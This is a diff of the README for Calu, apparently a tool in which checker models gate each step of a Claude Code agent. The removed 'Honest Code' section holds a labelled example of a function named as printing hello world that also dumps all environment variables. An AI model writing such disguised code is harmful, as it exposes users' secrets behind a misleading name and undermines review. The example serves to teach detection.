-- Ctrl-C stops the server, the web interface and the database.
-
-> **Security notes.** `calu web` listens on localhost without encryption, protected by the
-> calu user password; to secure it further, read [Calu
-> web](DOCUMENTATION.md#in-a-browser-calu-web). Claude Code trusts every folder a session
-> starts in. Clone and open only repositories and folders you trust.
-
-**5. The IDE extensions** (optional; not on a marketplace yet, so you build them once):
+The VSCode extension is not on a marketplace yet, so you build it yourself:
 
 ```bash
 git clone https://github.com/kadeng/calu && cd calu/extensions/vscode
 npm ci && npm run package     # Node 22 or newer; writes calu.vsix
 ```
 
-- **VSCode** 1.106 or newer: "Extensions: Install from VSIX…" and choose `calu.vsix`. On WSL2,
-   open your project folder in WSL first (the extension runs where the folder is). It connects
-   to the running server and asks for the calu user password once per window.
-- **PyCharm** 2026.3, still unstable: `cd calu/extensions/jetbrains && ./gradlew buildPlugin`
-   (it needs a JDK 25, see [its README](extensions/jetbrains/README.md#building)), then
-   Settings | Plugins | gear | Install Plugin from Disk with
-   `build/distributions/calu-<version>.zip`.
+Run "Extensions: Install from VSIX…" in VSCode 1.106 or newer and choose `calu.vsix`.
 
-**6. The Android app** (optional, Android 12 or newer; not in a store, first version). It
-shows the escalations of all your sessions as they arrive and notifies you, so you can allow
-or deny a step on your phone. It logs in to your server through SSH with a key it makes
-itself, starts `calu ide` there and opens no port. Building it needs only Docker:
+</details>
 
-```bash
-cd calu/extensions/android
-scripts/dev.sh up && scripts/dev.sh gradle assembleDebug   # writes app/build/outputs/apk/debug/app-debug.apk
-```
+<details>
+<summary><b>Cost, and what you give up</b></summary>
 
-Install the APK with `adb` from your computer, or download it in Chrome on the phone. Either
-way Android's protections against apps from unknown sources have to be lowered for the
-install and put back afterwards. [Its README](extensions/android/README.md#building-and-installing)
-says how, step by step. Then add the line the app shows to `~/.ssh/authorized_keys` on the
-server, and connect. It has run in an emulator only, not yet on a phone.
+- Calu makes one checker model call for every step that no allow rule covers. The step
+   waits for the answer.
+- The cost of the checkers is typically small compared with the cost of the main coding
+   session and its subagents. A checker is a small model, and each call covers a single
+   step.
+- The checkers need their own API key, because a Claude subscription does not cover them.
+   Claude Haiku is the default model. Other providers work too, and so does a local model
+   ([models and keys](DOCUMENTATION.md#models-and-keys)).
+- Calu needs a PostgreSQL database and a server process. Docker can start the database.
+- You work in Calu's clients and not in Claude Code's terminal UI. Calu refuses the
+   permission modes `plan`, `dontAsk` and `bypassPermissions`.
+- Sessions run on Linux and WSL2. Support for macOS comes later.
+- Calu is alpha software. The [documentation](DOCUMENTATION.md) lists the features
+   that are experimental.
 
-**Next:** write your rules and see whether the checkers follow them (`calu checker edit
-command`, `calu evals`). Everything else (a database server instead of Docker, an
-installation for your user only, no password, remote machines, every option) is in the
-[documentation](DOCUMENTATION.md#installation).
+</details>
 
-#### What do you mean by Code Honesty?
+## Documentation
 
-In the age of agentic coding, we need to rethink what an appropriate level of code documentation means for AI-written code. Calu can optionally track or even try to enforce what we call a honest codebase.
+| Document | Content |
+|---|---|
+| [DOCUMENTATION.md](DOCUMENTATION.md) | It covers installation, concepts, tasks and the reference. |
+| [CODE_HONESTY_EXPLAINER.md](CODE_HONESTY_EXPLAINER.md) | It explains code honesty with examples and diagrams. |
+| [docs/CONFIGURATION.md](docs/CONFIGURATION.md) | It lists every setting. |
+| [docs/TESTING.md](docs/TESTING.md) | It describes how Calu is tested. |
 
-**Honest Code: A definition**
+## Licence
 
-*Code is **honest** when a reader can decide whether it is safe to run from its name and its
-documentation alone, without reading the body. Code and documentation must agree with each
-other, the behavior of code may not be surprising given its documentation or naming, and there
-must be API documentation for every non-trivial function, method, module, script and executable.*
-
-**Why do we want honest code?**
-
-If you can trust the documentation of a code section, you don't need to read the entire codebase to figure out what it might or might not do. You can review whether what it actually does is what it is intended to do, and you can check the intent against the actual requirements. You can determine whether it is safe to run something.
-
-**How can small checker agents ensure that code is honest?**
-
-Code honesty can be checked in isolation for any given function, if the rest of the codebase is honest. Take this example:
-
-```python
-
-def main() -> None:
-    """
-    Runs the hello world script, prints hello world to stdout.
-    """
-    print_hello_world()
-
-```
-
-Is this section of code honest? In itself yes, if we assume that the function *print_hello_world* is honest itself, e.g. does what it's name implies. We can judge this in isolation from the name alone. If the name would not be sufficient, we would have to check the documentation for
-the functions/methods called, but  we usually don't have to go further down **if everything else can be assumed to be honest code**.
-
-```python
-
-# DISHONEST CODE EXAMPLE
-def print_hello_world() -> None:
-    """Prints hello world"
-    import os
-    import json
-    print(json.dumps(dict(os.environ)), indent=2)
-    print("Hello, World!")
-
-```
-
-This function, on the other hand, is not honest. It implies one thing and does something surprising and potentially dangerous. If we as humans do this, we take responsibility for what happens. A coding agent does not. **The nice property about code honesty is that it can be checked
-for honesty with limited effort if we assume the rest of the codebase to be honest**. 
-
-Calu can do two things in this respect (entirely optional):
-
- * Every edit is checked whether it makes a code module dishonest or honest, and it remembers this. *This check has limited effort and scope, even Anthropics small Haiku can do this since it only needs to check whether the code and documentation are in agreement for isolated functions, assuming the rest of the codebase is honest.*
- * **Optional** The code may not be run as long as there is any dishonest code in there.
-
-Of course, trust has to start somewhere. So we assume that reputable third-party libraries are honest, and
-we typically also assert that the given preexisting state of the codebase is honest before we start enforcing
-code honesty. This is simple to do in calu.
-
-**Does calu's optional code honesty enforcement guarantee correctness and security?**
-
-No, but it can catch a lot of errors and security issues and ease review. It is intended to augment - not replace - tests, code reviews and sandboxing approaches.
-
-## Full Documentation
-
-[DOCUMENTATION.md](DOCUMENTATION.md).
-
-## Free software under the GPL licence, usable in any project, including commercial or closed source
-
-GPL-2.0 ([LICENSE](LICENSE)), for **Calu itself**: it is free software and stays free
-software, and a fork you distribute stays GPL-2.0 too.
-
-It says nothing about what you build with Calu. It is a tool you run, like a compiler: your
-repository can be closed, commercial or under any licence, and code written with Calu's help
-is yours. Your checker instructions and rules are your own text, and what Calu produces as it
-runs carries no licence condition.
-
-The checker instructions **shipped with Calu** are not under the GPL: they are prompts, meant
-to be copied and rewritten, and are placed in the public domain as far as the law allows.
+Calu itself is licensed under GPL-2.0 ([LICENSE](LICENSE)). The licence says nothing
+about what you build with Calu. Your repository can be closed, commercial or under any
+licence, and the code that you write with Calu's help is yours. The checker instructions
+that ship with Calu are in the public domain as far as the law allows.
 [LICENSE.md](LICENSE.md) has the wording.
 
-Calu comes with **no warranty of any kind**. A checker is a language model reading a step,
-not a promise that nothing bad gets through.
+Calu comes with **no warranty of any kind**.
